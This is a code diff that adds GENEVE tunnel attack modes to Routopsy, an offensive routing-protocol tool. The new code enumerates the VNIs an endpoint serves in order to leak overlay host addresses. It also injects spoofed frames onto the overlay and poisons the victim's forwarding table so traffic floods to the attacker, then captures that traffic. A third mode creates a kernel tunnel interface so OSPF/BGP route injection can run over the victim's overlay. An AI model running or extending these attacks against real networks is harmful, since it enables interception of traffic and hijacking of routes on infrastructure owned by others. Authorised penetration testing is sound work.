@@ -1051,6 +1051,196 @@ def run_vxlan_connect(interface, target, vni_spec, port, local_ip, disconnect):
           '--vxlan-vni {} --vxlan-disconnect'.format(ifname, target, vni))
 
 
+def run_geneve_scan(interface, target, overlay, vni_spec, ports, timeout):
+    """Self-contained GENEVE overlay recon: sweep an endpoint's VNIs and report hits.
+
+    A GENEVE endpoint decapsulates any packet whose VNI it serves without
+    checking the outer source IP (VU#199397), so an encapsulated ARP probe that
+    draws a re-encapsulated reply both confirms the VNI and leaks overlay
+    IP/MACs behind the tunnel.
+    """
+    from routopsy.protocols import geneve
+
+    try:
+        vnis = geneve.parse_vni_range(vni_spec)
+    except ValueError as exc:
+        print(Fore.RED + Style.BRIGHT + '[-]Bad --geneve-vni range: {}'.format(exc))
+        sys.exit(1)
+
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]GENEVE recon against {} - {} VNI(s) on port(s) {} via {}'.format(
+              target, len(vnis), ','.join(str(p) for p in ports), interface))
+    if overlay:
+        print(Fore.YELLOW + Style.BRIGHT + '[-]Probing overlay subnet {}'.format(overlay))
+    else:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]No --geneve-overlay given; replies are less likely without a '
+              'real overlay target to ARP for.')
+
+    def _progress(vni, port, hits):
+        if hits:
+            print(Fore.GREEN + Style.BRIGHT +
+                  '[+]VNI {} LIVE on udp/{}'.format(vni, port))
+
+    results = geneve.scan(target, vnis, overlay, interface, ports=ports,
+                          timeout=timeout, progress=_progress)
+
+    if not results:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]No VNIs responded. The endpoint may serve a different range, use '
+              'a different port, or filter the probe source.')
+        return
+
+    print(Fore.GREEN + Style.BRIGHT + '\n[+]Discovered {} live VNI(s):'.format(len(results)))
+    for vni in sorted(results):
+        hits = results[vni]
+        print(Fore.GREEN + Style.BRIGHT + '    VNI {}:'.format(vni))
+        overlay_hosts = sorted({(h['inner_src_ip'], h['inner_src_mac'])
+                                for h in hits if h['inner_src_ip']})
+        if overlay_hosts:
+            for ip_addr, mac in overlay_hosts:
+                print('        overlay host {} ({})'.format(ip_addr, mac))
+        else:
+            print('        (confirmed live; no overlay host IP/MAC leaked in the reply)')
+
+
+def run_geneve_inject(interface, target, vni_spec, overlay, port, reach_ip,
+                      poison_mac, listen, timeout):
+    """Self-contained GENEVE overlay injection + FDB poisoning.
+
+    Once a VNI is known, the endpoint will decapsulate and bridge anything we
+    send for it. This proves an L3 foothold (ICMP echo onto the overlay),
+    optionally poisons the victim FDB so overlay traffic floods back to us, and
+    optionally sniffs that flooded traffic.
+    """
+    from routopsy.protocols import geneve
+
+    try:
+        vnis = geneve.parse_vni_range(vni_spec)
+    except ValueError as exc:
+        print(Fore.RED + Style.BRIGHT + '[-]Bad --geneve-vni range: {}'.format(exc))
+        sys.exit(1)
+    if len(vnis) != 1:
+        print(Fore.RED + Style.BRIGHT +
+              '[-]--geneve-inject targets one overlay: give a single --geneve-vni '
+              '(e.g. 5000), not a range.')
+        sys.exit(1)
+    vni = vnis[0]
+
+    if overlay:
+        targets, overlay_src = geneve._overlay_probe_targets(overlay)
+        default_reach = targets[0]
+    else:
+        overlay_src = '192.0.2.254'
+        default_reach = None
+    reach_target = reach_ip or default_reach
+
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]GENEVE inject against {} VNI {} on udp/{} via {}'.format(
+              target, vni, port, interface))
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]Spoofing overlay source {}'.format(overlay_src))
+
+    if reach_target:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]Testing overlay reachability: ICMP echo -> {}'.format(reach_target))
+        res = geneve.reach_overlay(target, vni, reach_target, overlay_src,
+                                   interface, port=port, timeout=timeout)
+        if res['reached']:
+            print(Fore.GREEN + Style.BRIGHT +
+                  '[+]OVERLAY FOOTHOLD CONFIRMED: echo reply from {} ({}) in {} ms'.format(
+                      res['reply_src_ip'], res['reply_src_mac'] or '?', res['rtt_ms']))
+            if res['target_mac']:
+                print('    resolved {} -> {}'.format(reach_target, res['target_mac']))
+        else:
+            print(Fore.RED + Style.BRIGHT +
+                  '[-]No echo reply. The host may be down, not answer ICMP, or the '
+                  'VNI/port may be wrong.')
+    else:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]No reach target (pass --geneve-reach or --geneve-overlay) - '
+              'skipping the reachability test.')
+
+    if poison_mac:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]Poisoning victim FDB: announcing {} as {} on the overlay'.format(
+                  poison_mac, overlay_src))
+        sent = geneve.poison_fdb(target, vni, poison_mac, overlay_src, interface,
+                                 port=port, count=5)
+        print(Fore.GREEN + Style.BRIGHT +
+              '[+]Sent {} gratuitous ARP frame(s); the endpoint should now tunnel '
+              '{} traffic to us.'.format(sent, poison_mac))
+
+    if listen:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]Listening {}s for overlay frames flooded to us...'.format(listen))
+        seen = geneve.sniff_overlay(target, interface, port=port, timeout=listen,
+                                    vni=vni)
+        if not seen:
+            print(Fore.YELLOW + Style.BRIGHT + '[-]No overlay frames captured.')
+        else:
+            print(Fore.GREEN + Style.BRIGHT + '[+]Captured {} overlay frame(s):'.format(len(seen)))
+            for rec in seen:
+                print('    VNI {} {} -> {}  {}'.format(
+                    rec['vni'], rec['eth_src'], rec['eth_dst'], rec['summary']))
+
+
+def run_geneve_connect(interface, target, vni_spec, port, local_ip, disconnect):
+    """Self-contained kernel-GENEVE plumbing for Phase 3 routing follow-through.
+
+    Creates (or with ``disconnect`` removes) a kernel GENEVE netdev joined to the
+    victim VNI, giving the host a real interface on the overlay so Routopsy's
+    normal --scan/--attack engine can peer a routing protocol over it.
+    """
+    from routopsy.protocols import geneve
+
+    try:
+        vnis = geneve.parse_vni_range(vni_spec)
+    except ValueError as exc:
+        print(Fore.RED + Style.BRIGHT + '[-]Bad --geneve-vni range: {}'.format(exc))
+        sys.exit(1)
+    if len(vnis) != 1:
+        print(Fore.RED + Style.BRIGHT +
+              '[-]--geneve-connect targets one overlay: give a single --geneve-vni '
+              '(e.g. 5000), not a range.')
+        sys.exit(1)
+    vni = vnis[0]
+    ifname = geneve.geneve_interface_name(vni)
+
+    if disconnect:
+        print(Fore.YELLOW + Style.BRIGHT + '[-]Removing kernel GENEVE netdev {}'.format(ifname))
+        if geneve.tear_down_geneve(ifname):
+            print(Fore.GREEN + Style.BRIGHT + '[+]Removed {}'.format(ifname))
+        else:
+            print(Fore.RED + Style.BRIGHT +
+                  '[-]Could not remove {} (already gone, or not root?).'.format(ifname))
+        return
+
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]Bringing up kernel GENEVE {} -> VNI {} (remote {} udp/{})'.format(
+              ifname, vni, target, port))
+    try:
+        geneve.bring_up_geneve(vni, target, local_ip=local_ip, port=port,
+                               name=ifname)
+    except Exception as exc:
+        print(Fore.RED + Style.BRIGHT +
+              '[-]Failed to bring up {}: {}\n'
+              '    Needs root (run under sudo) and a bare-metal host -- kernel '
+              'tunnel creation hangs some virtio VMs.'.format(ifname, exc))
+        sys.exit(1)
+
+    print(Fore.GREEN + Style.BRIGHT + '[+]{} is up{}'.format(
+        ifname, ' with {}'.format(local_ip) if local_ip else ''))
+    print(Fore.CYAN + Style.BRIGHT +
+          '[+]Now peer a routing protocol over the overlay, e.g.:\n'
+          '      sudo -E uv run routopsy --scan --attack '
+          '--protocol ospf --interface {} --target <overlay-neighbour> '
+          '--inject <prefix>\n'
+          '    When done, tear it down:\n'
+          '      sudo -E uv run routopsy --geneve-connect {} '
+          '--geneve-vni {} --geneve-disconnect'.format(ifname, target, vni))
+
+
 def _collect_speakers(visibility):
     """Populate the report's discovered-speaker list from the scan results."""
     for p in vulnerable_ospf_packets:
@@ -1450,6 +1640,17 @@ def cli():
     parser.add_argument('--vxlan-connect', required=False, metavar='VTEP_IP', help='VXLAN routing follow-through (Phase 3): create a kernel VXLAN netdev joined to the victim VNI (remote = this VTEP), giving the host a real interface on the overlay so the normal --scan/--attack engine can peer OSPF/BGP over it. Needs --interface (underlay dev), a single --vxlan-vni, and root. Bare metal only. Pair with --vxlan-local-ip; remove with --vxlan-disconnect.')
     parser.add_argument('--vxlan-local-ip', required=False, metavar='CIDR', help='Overlay IP to assign to the kernel VTEP for --vxlan-connect, e.g. 10.123.123.66/24.')
     parser.add_argument('--vxlan-disconnect', required=False, action='store_true', help='Tear down the kernel VTEP created by --vxlan-connect (uses --vxlan-vni to derive the interface name).')
+    parser.add_argument('--geneve-scan', required=False, metavar='ENDPOINT_IP', help='GENEVE recon (self-contained): enumerate which VNIs a target endpoint serves (udp/6081) by sweeping it with encapsulated ARP probes. Same VU#199397 decapsulate-and-route flaw as VXLAN/GRE; also the fabric behind AWS Gateway Load Balancer appliance insertion. Needs --interface. Pair with --geneve-overlay for the best chance of leaking overlay hosts.')
+    parser.add_argument('--geneve-overlay', required=False, metavar='CIDR', help='Overlay subnet expected behind the GENEVE endpoint (e.g. 10.123.123.0/24); Routopsy ARPs for likely hosts in it to confirm VNIs and leak overlay IP/MACs.')
+    parser.add_argument('--geneve-vni', required=False, default='1-100', metavar='RANGE', help='VNI range to sweep for --geneve-scan. Comma/range syntax, e.g. "5000" or "1-100,9000-9003". Default 1-100.')
+    parser.add_argument('--geneve-port', required=False, metavar='PORT', help='UDP port(s) to probe for --geneve-scan (comma-separated). Default 6081. For --geneve-inject/--geneve-connect a single port is used (default 6081).')
+    parser.add_argument('--geneve-inject', required=False, metavar='ENDPOINT_IP', help='GENEVE overlay injection (self-contained): once a VNI is known, inject frames onto the overlay. Proves an L3 foothold (ICMP echo), and with --geneve-poison/--geneve-listen poisons the victim FDB and captures flooded traffic. Needs --interface and a single --geneve-vni.')
+    parser.add_argument('--geneve-reach', required=False, metavar='IP', help='Overlay IP to ICMP-echo through the endpoint for --geneve-inject (defaults to the first host of --geneve-overlay, typically the gateway/SVI).')
+    parser.add_argument('--geneve-poison', required=False, metavar='MAC', help='Poison the victim endpoint FDB for --geneve-inject: announce this inner MAC as ours so overlay traffic for it floods to us. Use a victim host MAC, or ff:ff:ff:ff:ff:ff for broadcast/unknown-unicast.')
+    parser.add_argument('--geneve-listen', required=False, type=int, metavar='SECONDS', help='After injecting/poisoning, passively capture overlay frames flooded to us for this many seconds.')
+    parser.add_argument('--geneve-connect', required=False, metavar='ENDPOINT_IP', help='GENEVE routing follow-through (Phase 3): create a kernel GENEVE netdev joined to the victim VNI (remote = this endpoint), giving the host a real interface on the overlay so the normal --scan/--attack engine can peer OSPF/BGP over it. Needs a single --geneve-vni and root. Bare metal only. Pair with --geneve-local-ip; remove with --geneve-disconnect.')
+    parser.add_argument('--geneve-local-ip', required=False, metavar='CIDR', help='Overlay IP to assign to the kernel GENEVE netdev for --geneve-connect, e.g. 10.123.123.66/24.')
+    parser.add_argument('--geneve-disconnect', required=False, action='store_true', help='Tear down the kernel GENEVE netdev created by --geneve-connect (uses --geneve-vni to derive the interface name).')
     parser.add_argument('--gre-scan', required=False, metavar='ENDPOINT_IP', help='GRE recon (self-contained): test whether a GRE tunnel endpoint decapsulates unvalidated GRE and routes the inner packet inward (CVE-2024-7595). Sends a GRE-wrapped ICMP echo whose inner source is ours and watches for the reply to return un-encapsulated. Needs --interface. Pair with --gre-inner-target or --gre-overlay.')
     parser.add_argument('--gre-overlay', required=False, metavar='CIDR', help='Network expected behind the GRE endpoint (e.g. 10.20.20.0/24); Routopsy probes the likely hosts in it (.1/.254) as inner targets for --gre-scan.')
     parser.add_argument('--gre-inner-target', required=False, metavar='IP', help='A single internal IP to probe as the inner destination for --gre-scan (e.g. the endpoint\'s inside interface or a host behind it). Overrides --gre-overlay.')
@@ -1694,6 +1895,63 @@ def cli():
             connect_port = _vxlan.VXLAN_DEFAULT_PORT
         run_vxlan_connect(args.interface, args.vxlan_connect, args.vxlan_vni,
                           connect_port, args.vxlan_local_ip, args.vxlan_disconnect)
+        sys.exit(0)
+
+    # --geneve-scan is a self-contained recon mode: sweep a GENEVE endpoint's
+    # VNIs (udp/6081) and report which it decapsulates. Handle and exit.
+    if args.geneve_scan:
+        if not args.interface or not utility.check_if_interface_exists(args.interface):
+            print('Please provide a valid --interface for --geneve-scan.')
+            sys.exit(1)
+        if args.geneve_port:
+            try:
+                g_ports = [int(p) for p in str(args.geneve_port).split(',') if p.strip()]
+            except ValueError:
+                print('--geneve-port must be comma-separated port numbers.')
+                sys.exit(1)
+        else:
+            from routopsy.protocols import geneve as _geneve
+            g_ports = [_geneve.GENEVE_DEFAULT_PORT]
+        run_geneve_scan(args.interface, args.geneve_scan, args.geneve_overlay,
+                        args.geneve_vni, g_ports,
+                        float(args.scan_timeout) if args.scan_timeout else 2.0)
+        sys.exit(0)
+
+    # --geneve-inject is the Phase 2 companion: a self-contained overlay
+    # injection / FDB-poison mode. Handle and exit.
+    if args.geneve_inject:
+        if not args.interface or not utility.check_if_interface_exists(args.interface):
+            print('Please provide a valid --interface for --geneve-inject.')
+            sys.exit(1)
+        if args.geneve_port:
+            try:
+                g_inject_port = int(str(args.geneve_port).split(',')[0])
+            except ValueError:
+                print('--geneve-port must be a port number.')
+                sys.exit(1)
+        else:
+            from routopsy.protocols import geneve as _geneve
+            g_inject_port = _geneve.GENEVE_DEFAULT_PORT
+        run_geneve_inject(args.interface, args.geneve_inject, args.geneve_vni,
+                          args.geneve_overlay, g_inject_port, args.geneve_reach,
+                          args.geneve_poison, args.geneve_listen,
+                          float(args.scan_timeout) if args.scan_timeout else 2.0)
+        sys.exit(0)
+
+    # --geneve-connect is the Phase 3 kernel-netdev plumbing: create/remove a
+    # kernel GENEVE netdev so the normal engine can route over the overlay.
+    if args.geneve_connect:
+        if args.geneve_port:
+            try:
+                g_connect_port = int(str(args.geneve_port).split(',')[0])
+            except ValueError:
+                print('--geneve-port must be a port number.')
+                sys.exit(1)
+        else:
+            from routopsy.protocols import geneve as _geneve
+            g_connect_port = _geneve.GENEVE_DEFAULT_PORT
+        run_geneve_connect(args.interface, args.geneve_connect, args.geneve_vni,
+                           g_connect_port, args.geneve_local_ip, args.geneve_disconnect)
         sys.exit(0)
 
     # --lldp-scan is a self-contained passive L2 recon mode: listen for LLDP
